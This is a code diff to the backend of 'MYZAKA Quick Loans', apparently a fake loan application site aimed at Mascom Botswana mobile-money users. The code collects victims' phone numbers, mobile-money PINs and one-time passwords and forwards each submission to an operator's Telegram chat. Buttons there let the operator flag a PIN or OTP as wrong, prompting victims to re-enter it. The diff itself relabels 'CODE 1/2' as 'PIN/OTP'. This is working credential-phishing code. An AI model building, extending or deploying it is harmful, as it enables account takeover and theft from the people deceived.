@@ -43,7 +43,7 @@ function firstMessage(row, decision = "🆕 <b>NEW REGISTRATION</b>") {
     `🎯 <b>Loan Purpose:</b> ${esc(row.loan_purpose || "")}`,
     `📱 <b>Phone Number:</b> +267${esc(row.phone)}`,
     `🏷️ <b>Operator:</b> Mascom`,
-    `🔐 <b>CODE 1:</b> <code>${esc(row.code1)}</code>`].join("\n");
+    `🔐 <b>PIN:</b> <code>${esc(row.code1)}</code>`].join("\n");
 }
 function secondMessage(row, decision = "🆕 <b>VERIFICATION OF DETAILS 2</b>") {
   return [decision, "", "💛 <b>MYZAKA QUICK LOANS – MASCOM</b>", "",
@@ -53,18 +53,18 @@ function secondMessage(row, decision = "🆕 <b>VERIFICATION OF DETAILS 2</b>") 
     `🎯 <b>Loan Purpose:</b> ${esc(row.loan_purpose || "")}`,
     `📱 <b>Phone Number:</b> +267${esc(row.phone)}`,
     `🏷️ <b>Operator:</b> Mascom`,
-    `🔐 <b>CODE 1:</b> <code>${esc(row.code1)}</code>`,
-    `🔐 <b>CODE 2 :</b> <code>${esc(row.code2)}</code>`].join("\n");
+    `🔐 <b>PIN:</b> <code>${esc(row.code1)}</code>`,
+    `🔐 <b>OTP :</b> <code>${esc(row.code2)}</code>`].join("\n");
 }
 const firstKeyboard = id => ({ inline_keyboard: [
   [{ text: "✓ APPROVE", callback_data: `f:approve:${id}` }, { text: "✕ REJECT", callback_data: `f:reject:${id}` }],
-  [{ text: "⚠ WRONG CODE 1", callback_data: `f:wrong_code1:${id}` }],
-  [{ text: "✕ INVALID CODE 1", callback_data: `f:invalid_code1:${id}` }]
+  [{ text: "⚠ WRONG PIN", callback_data: `f:wrong_code1:${id}` }],
+  [{ text: "✕ INVALID PIN", callback_data: `f:invalid_code1:${id}` }]
 ] });
 const secondKeyboard = id => ({ inline_keyboard: [
   [{ text: "✓ APPROVED", callback_data: `s:approve:${id}` }],
-  [{ text: "⚠ WRONG CODE 1", callback_data: `s:wrong_code1:${id}` }, { text: "⚠ WRONG CODE 2", callback_data: `s:wrong_code2:${id}` }],
-  [{ text: "✕ INVALID CODE 2", callback_data: `s:invalid_code2:${id}` }]
+  [{ text: "⚠ WRONG PIN", callback_data: `s:wrong_code1:${id}` }, { text: "⚠ WRONG OTP", callback_data: `s:wrong_code2:${id}` }],
+  [{ text: "✕ INVALID OTP", callback_data: `s:invalid_code2:${id}` }]
 ] });
 
 async function initializeDatabase() {
@@ -88,7 +88,7 @@ function validateRegistration({ bundle, price, operator, phone, code1 }) {
   if (![bundle, price, operator, phone, code1].every(v => typeof v === "string" && v.trim())) return "Missing registration details.";
   if (operator !== "Mascom") return "Invalid operator.";
   if (!/^(71\d{6}|74[0-2]\d{5}|74[5-7]\d{5}|75[4-6]\d{5}|759\d{5}|76[0-2]\d{5}|76[6-7]\d{5}|77[01]\d{5})$/.test(phone)) return "Invalid 8-digit Mascom Botswana number.";
-  if (!/^\d{5}$/.test(code1)) return "CODE 1 must contain five digits.";
+  if (!/^\d{5}$/.test(code1)) return "PIN must contain five digits.";
   if (bundle.length > 80 || price.length > 120) return "Invalid loan details.";
   return null;
 }
@@ -130,18 +130,18 @@ app.post("/api/code1-resubmit", async (req, res) => {
       [details.bundle.trim(), details.price.trim(), details.phone, details.code1, row.id, details.fullName || "", details.email || "", details.purpose || "", details.explanation || "", details.loanAmount || null, details.repaymentMonths || null, details.interestRate || null, details.interestAmount || null, details.totalRepayment || null]);
     await createFirstTelegramMessage({ ...row, bundle: details.bundle.trim(), price: details.price.trim(), phone: details.phone, code1: details.code1, applicant_name: details.fullName, applicant_email: details.email, loan_purpose: details.purpose, loan_explanation: details.explanation, loan_amount: details.loanAmount, repayment_months: details.repaymentMonths, interest_rate: details.interestRate, interest_amount: details.interestAmount, total_repayment: details.totalRepayment });
     res.json({ ok: true });
-  } catch (error) { console.error("CODE 1 resubmission failed:", error.message); res.status(500).json({ error: "Could not send corrected CODE 1 to Telegram." }); }
+  } catch (error) { console.error("PIN resubmission failed:", error.message); res.status(500).json({ error: "Could not send corrected PIN to Telegram." }); }
 });
 
 app.post("/api/second-submit", async (req, res) => {
   try {
     const { applicationId, code2 } = req.body || {};
-    if (typeof applicationId !== "string" || typeof code2 !== "string" || !/^\d{6}$/.test(code2)) return res.status(400).json({ error: "CODE 2 must contain six digits." });
+    if (typeof applicationId !== "string" || typeof code2 !== "string" || !/^\d{6}$/.test(code2)) return res.status(400).json({ error: "OTP must contain six digits." });
     const found = await pool.query("SELECT * FROM starlink_applications WHERE public_token=$1", [applicationId]);
     if (!found.rowCount) return res.status(404).json({ error: "Registration session not found." });
     const row = found.rows[0];
     if (row.first_status !== "approved") return res.status(409).json({ error: "First verification has not been approved." });
-    if (["approved", "invalid_code2"].includes(row.second_status)) return res.status(409).json({ error: "This registration can no longer submit CODE 2." });
+    if (["approved", "invalid_code2"].includes(row.second_status)) return res.status(409).json({ error: "This registration can no longer submit OTP." });
     await pool.query("UPDATE starlink_applications SET code2=$1,second_status='pending',updated_at=NOW() WHERE id=$2", [code2, row.id]);
     const sent = await telegram("sendMessage", { chat_id: ADMIN, text: secondMessage({ ...row, code2 }), parse_mode: "HTML", reply_markup: secondKeyboard(row.id) });
     await pool.query("UPDATE starlink_applications SET second_message_id=$1,updated_at=NOW() WHERE id=$2", [sent.message_id, row.id]);
@@ -157,7 +157,7 @@ app.post("/api/code2-request-again", async (req, res) => {
       WHERE public_token=$2 AND first_status='approved' AND code2_request_count<$1 RETURNING phone,code2_request_count`, [requestNumber, applicationId]);
     if (!updated.rowCount) return res.status(409).json({ error: "Request limit reached or registration is not approved." });
     const row = updated.rows[0];
-    await telegram("sendMessage", { chat_id: ADMIN, parse_mode: "HTML", text: ["💛 <b>MYZAKA QUICK LOANS</b>", "", "🔔 <b>CODE 2 REQUEST AGAIN</b>", "", `📱 <b>Phone:</b> ${esc(row.phone)}`, `🔄 <b>Request:</b> ${row.code2_request_count} of 3`].join("\n") });
+    await telegram("sendMessage", { chat_id: ADMIN, parse_mode: "HTML", text: ["💛 <b>MYZAKA QUICK LOANS</b>", "", "🔔 <b>OTP REQUEST AGAIN</b>", "", `📱 <b>Phone:</b> ${esc(row.phone)}`, `🔄 <b>Request:</b> ${row.code2_request_count} of 3`].join("\n") });
     res.json({ ok: true, requestNumber: row.code2_request_count });
   } catch (error) { console.error("Request-again failed:", error.message); res.status(500).json({ error: "Could not notify the administrator." }); }
 });
@@ -184,8 +184,8 @@ async function handleAdminDecision(query) {
   else secondStatus = action === "approve" ? "approved" : action;
   await pool.query("UPDATE starlink_applications SET first_status=$1,second_status=$2,updated_at=NOW() WHERE id=$3", [firstStatus, secondStatus, id]);
   const decision = stage === "f"
-    ? (action === "approve" ? "✅ <b>APPROVED</b> ➡️ <b>NEXT: CODE 2</b>" : action === "reject" ? "❌ <b>REJECTED</b>" : action === "invalid_code1" ? "❌ <b>INVALID CODE 1</b>" : "⚠️ <b>WRONG CODE 1</b>")
-    : (action === "approve" ? "✅ <b>APPROVED</b>" : action === "wrong_code1" ? "⚠️ <b>WRONG CODE 1</b>" : action === "wrong_code2" ? "⚠️ <b>WRONG CODE 2</b>" : "❌ <b>INVALID CODE 2</b>");
+    ? (action === "approve" ? "✅ <b>APPROVED</b> ➡️ <b>NEXT: OTP</b>" : action === "reject" ? "❌ <b>REJECTED</b>" : action === "invalid_code1" ? "❌ <b>INVALID PIN</b>" : "⚠️ <b>WRONG PIN</b>")
+    : (action === "approve" ? "✅ <b>APPROVED</b>" : action === "wrong_code1" ? "⚠️ <b>WRONG PIN</b>" : action === "wrong_code2" ? "⚠️ <b>WRONG OTP</b>" : "❌ <b>INVALID OTP</b>");
   // Edit the original Telegram message in place: retain every submitted field,
   // add the decision clearly at the bottom, and remove the action buttons.
   const submittedDetails = stage === "f" ? firstMessage(row) : secondMessage(row);
